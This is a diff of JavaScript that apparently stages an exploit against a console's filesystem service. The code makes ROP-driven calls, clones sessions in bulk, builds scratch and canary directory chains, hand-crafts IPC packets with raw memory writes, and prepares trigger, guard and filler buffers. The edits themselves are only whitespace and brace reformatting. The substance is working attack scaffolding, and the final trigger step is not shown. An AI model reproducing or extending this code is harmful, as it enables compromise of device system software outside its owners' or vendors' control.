@@ -41,6 +41,7 @@ const {
 export async function borrowRawThreadScheduling() {
     // S1: Borrow raw-thread scheduling.
     const rawScheduling = borrowThreadScheduling();
+
     if (!rawScheduling) {
         return failedStep("raw-thread-scheduling-unavailable");
     }
@@ -77,6 +78,7 @@ export async function openFspSessions({helpers}) {
   };
     // S2: Root session + two save clones.
     rootSession = openFspSession();
+
     if (!rootSession) {
         return failedStep("fsp-session-open-failed");
     }
@@ -87,17 +89,21 @@ export async function openFspSessions({helpers}) {
     });
 
     var saveMount = getMountHandle("save");
+
     if (!saveMount) {
          cleanupHandles();
         return failedStep("save-mount-unavailable");
     }
 
     savedHandle = cloneObject(saveMount.handle, saveMount.objId);
+
     if (!savedHandle) {
          cleanupHandles();
         return failedStep("save-filesystem-clone-failed");
     }
+
     temporaryHandle = cloneObject(saveMount.handle, saveMount.objId);
+
     if (!temporaryHandle) {
          cleanupHandles();
         return failedStep("temporary-filesystem-clone-failed");
@@ -134,16 +140,18 @@ export async function createScratchTree({
     selectedDir = SCRATCH_DIR + "/selected";
     var segmentSalt = Number(call_rop(F_Tick) & 0x1FFFFFFFFFFFn).toString(10);
     segments = ["S0_" + segmentSalt, "S1_" + segmentSalt, "S2_" + segmentSalt];
-    var markerPath = SCRATCH_DIR + "/" + segments[0] + "/" + segments[1] +
-        "/" + segments[2] + "/SPAN_MARKER";
+    var markerPath = SCRATCH_DIR + "/" + segments[0] + "/" + segments[1] + "/" + segments[2] + "/SPAN_MARKER";
 
     var scratchBefore = ipcGetEntryType(savedHandle, SCRATCH_DIR);
+
     if (scratchBefore.error !== 0x202) {
         cleanupHandles();
         return failedStep("scratch-path-must-be-absent",
             "result=" + hex32(scratchBefore.error));
     }
+
     var spaceBefore = ipcFreeSpace(savedHandle, "/");
+
     if (spaceBefore.error !== 0 || spaceBefore.bytes <= config.DIRTY_FILE_SIZE + 0x500000) {
         cleanupHandles();
         return failedStep("insufficient-save-free-space",
@@ -154,6 +162,7 @@ export async function createScratchTree({
 
     var scratchRootResult = ipcCreateDirectory(savedHandle, SCRATCH_DIR);
     var scratchCommitResult = null;
+
     if (scratchRootResult === 0) {
         scratchCommitResult = ipcCommit(savedHandle);
     }
@@ -168,6 +177,7 @@ export async function createScratchTree({
 
     var dirtyFileResult = ipcCreateFile(savedHandle, dirtyFilePath,
         config.DIRTY_FILE_SIZE);
+
     if (dirtyFileResult !== 0) {
         removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
         return failedStep("dirty-file-create-failed",
@@ -181,15 +191,18 @@ export async function createScratchTree({
     var canaryMkdirFailure = null;
     for (var i = 2; i < canaryParts.length; i++) {
         var rc = ipcCreateDirectory(savedHandle, "/" + canaryParts.slice(0, i).join("/"));
+
         if (rc !== 0 && (rc & 0x3FFFFF) !== 0x402) {
             canaryOk = false;
             canaryMkdirFailure = {index: i, pathLength: canaryParts
                 .slice(0, i).join("/").length + 1, result: rc};
             break;
         }
+
         canaryDirectories++;
     }
     var canaryCreateResult = 0xFFFFFFFF;
+
     if (canaryOk) {
         canaryCreateResult = ipcCreateFile(savedHandle, canaryPath, 1);
     }
@@ -199,11 +212,10 @@ export async function createScratchTree({
         return failedStep("canary-chain-create-failed",
             "pathLen=" + canaryPath.length + "; dirs=" +
             canaryDirectories + "/" + (canaryParts.length - 2) +
-            (canaryMkdirFailure ? "; mkdirAt=" + canaryMkdirFailure.index +
-                "; mkdirLen=" + canaryMkdirFailure.pathLength +
-                "; mkdirResult=" + hex32(canaryMkdirFailure.result) : "") +
-            "; create=" + hex32(canaryCreateResult));
+            (canaryMkdirFailure ? "; mkdirAt=" + canaryMkdirFailure.index + "; mkdirLen=" + canaryMkdirFailure.pathLength +
+                "; mkdirResult=" + hex32(canaryMkdirFailure.result) : "") + "; create=" + hex32(canaryCreateResult));
     }
+
     // Empty-path abort control result.
     setupPkt = allocPage(0x2000);
     setupPath = allocPage(0x1000);
@@ -213,24 +225,29 @@ export async function createScratchTree({
     write32(setupPkt + 0x10n, 0x49434653n);
     write32(setupPkt + 0x18n, 7n);
     var abortTransport = Number(sendIPC(savedHandle, setupPkt)) >>> 0;
+
     if (abortTransport !== 0) {
         removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
         return failedStep("abort-control-transport-failed",
             "transport=" + hex32(abortTransport));
     }
+
     abortControlCanonical = cmifReply(setupPkt).result & 0x3FFFFF;
 
     // Selected directory and SPAN tree via temporary.
     var selectedDirectoryResult = ipcCreateDirectory(savedHandle, selectedDir);
+
     if (selectedDirectoryResult !== 0) {
         removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
         return failedStep("selected-directory-create-failed",
             "result=" + hex32(selectedDirectoryResult));
     }
+
     var running = SCRATCH_DIR;
     for (var i = 0; i < segments.length; i++) {
         running += "/" + segments[i];
         var spanDirectoryResult = ipcCreateDirectory(temporaryHandle, running);
+
         if (spanDirectoryResult !== 0) {
             removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
             return failedStep("span-directory-create-failed",
@@ -238,6 +255,7 @@ export async function createScratchTree({
         }
     }
     var spanMarkerResult = ipcCreateFile(temporaryHandle, markerPath, 1);
+
     if (spanMarkerResult !== 0) {
         removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
         return failedStep("span-marker-create-failed",
@@ -250,6 +268,7 @@ export async function createScratchTree({
     // dirty write and can push total outstanding bytes past the BC save
     // dirty cap (~8 MiB), poisoning the FS session.
     var scratchTreeCommitResult = ipcCommit(savedHandle);
+
     if (scratchTreeCommitResult !== 0) {
         removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
         return failedStep("scratch-tree-commit-failed",
@@ -277,6 +296,7 @@ export async function openStorageAndClones({
     });
     // S4: Primary IStorage + clones.
     storageHandle = openContentStorage(rootSession);
+
     if (!storageHandle) {
         removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
         return failedStep("primary-storage-open-failed");
@@ -284,18 +304,26 @@ export async function openStorageAndClones({
 
     for (var i = 0; i < 6; i++) {
         var h = cloneFsSession(savedHandle);
+
         if (!h) {
-            removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
+            removeScratchTree(savedHandle, SCRATCH_DIR);
+            cleanupHandles();
             return failedStep("save-filesystem-clone-failed",
-                "index=" + i); }
+                "index=" + i);
+        }
+
         saveClones.push(h);
     }
     for (var i = 0; i < 4; i++) {
         var h = cloneFsSession(rootSession);
+
         if (!h) {
-            removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
+            removeScratchTree(savedHandle, SCRATCH_DIR);
+            cleanupHandles();
             return failedStep("root-filesystem-clone-failed",
-                "index=" + i); }
+                "index=" + i);
+        }
+
         rootClones.push(h);
     }
 
@@ -318,6 +346,7 @@ export async function openTriggerHandles({
     // S5: Trigger handles.
     triggerHandle = cloneFsSession(savedHandle);
     extentTriggerHandle = cloneFsSession(temporaryHandle);
+
     if (!triggerHandle || !extentTriggerHandle) {
         removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
         return failedStep("trigger-handle-clone-failed",
@@ -349,7 +378,9 @@ export function allocatePacketBuffers({
     extentTotal = config.EXTENT_SIZE + 1;
     triggerBuf = allocPage(0x2000);
     fragmentBufs = [];
-    for (var i = 0; i < 4; i++) fragmentBufs.push(allocPage(0x2000));
+    for (var i = 0; i < 4; i++) {
+        fragmentBufs.push(allocPage(0x2000));
+    }
 
     canaryBufMem = allocPage(0x1000);
     writeStr(canaryBufMem, canaryPath);
@@ -368,7 +399,9 @@ export function allocatePacketBuffers({
     writeStr(fillerBuf0, fillerSrc);
     writeStr(fillerBuf1, fillerDst);
 
-  return {ok: true, canaryBufMem, extentTotal, fillerBuf0, fillerBuf1, fillerDst, fillerSrc, fragmentBufs, guardBuf0, guardBuf1, guardPath, guardPathC, triggerBuf};
+  return {ok: true, canaryBufMem, extentTotal, fillerBuf0, fillerBuf1,
+      fillerDst, fillerSrc, fragmentBufs, guardBuf0, guardBuf1, guardPath,
+      guardPathC, triggerBuf};
 }
 
 export function buildIpcRequests({
@@ -388,7 +421,9 @@ export function buildIpcRequests({
   let prePkt;
     // S7: IPC request packets.
     REQ = [];
-    for (var i = 0; i < 13; i++) REQ.push(allocPage(0x2000));
+    for (var i = 0; i < 13; i++) {
+        REQ.push(allocPage(0x2000));
+    }
 
     // Role 0: Commit (cmd 10)
     prepPacket(REQ[0], 4, 8, [[16, 0x49434653], [24, 10]]);
@@ -495,6 +530,7 @@ export async function checkPathPair({
         : null;
     var guardControlOk = guardControl ? guardControl.ok : null;
     var controlOk = Boolean(fillerControlOk && guardControlOk);
+
     if (!controlOk) {
         removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
         return failedStep("path-pair-control-failed",
@@ -504,6 +540,7 @@ export async function checkPathPair({
 
     // Auxiliary IStorage.
     auxiliaryStorageHandle = openContentStorage(rootSession);
+
     if (!auxiliaryStorageHandle) {
         removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
         return failedStep("auxiliary-storage-open-failed");
@@ -521,7 +558,10 @@ export function applyCmifContexts({
     // S9: CMIF contexts.
     for (var i = 0; i < 13; i++) {
         var ctx = (i === 0 || (i >= 2 && i <= 5)) ? 3 : 9;
-        if (i !== 9) applyCmifContext(REQ[i], ctx);
+
+        if (i !== 9) {
+            applyCmifContext(REQ[i], ctx);
+        }
     }
     applyCmifContext(pinPkt, 9);
     applyCmifContext(clearPkt, 9);
